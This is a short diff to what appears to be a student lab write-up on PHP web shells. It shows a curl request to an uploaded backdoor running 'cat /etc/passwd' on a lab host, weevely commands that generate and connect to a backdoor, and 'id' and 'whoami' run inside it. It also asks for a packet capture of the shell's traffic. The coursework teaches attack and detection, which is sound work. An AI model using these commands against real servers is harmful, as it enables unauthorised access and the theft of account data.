@@ -27,6 +27,10 @@ curl 'http://10.0.5.25/upload/simple-backdoor.php?cmd=cat+/etc/passwd'
 ```
 weevely generate pass /home/champuser/week8/weevelyBackdoor.php
 weevely http://10.0.5.25/upload/weevelyBackdoor.php pass
+* inside weevly, do the following
+id
+whoami
+
 ```
 Deliverable 3.  Provide a screenshot similar to the one below that displays the encoded tcp stream from a weevely dump of /etc/passwd.  Make sure to use a capture filter of port 80, to limit traffic.
 
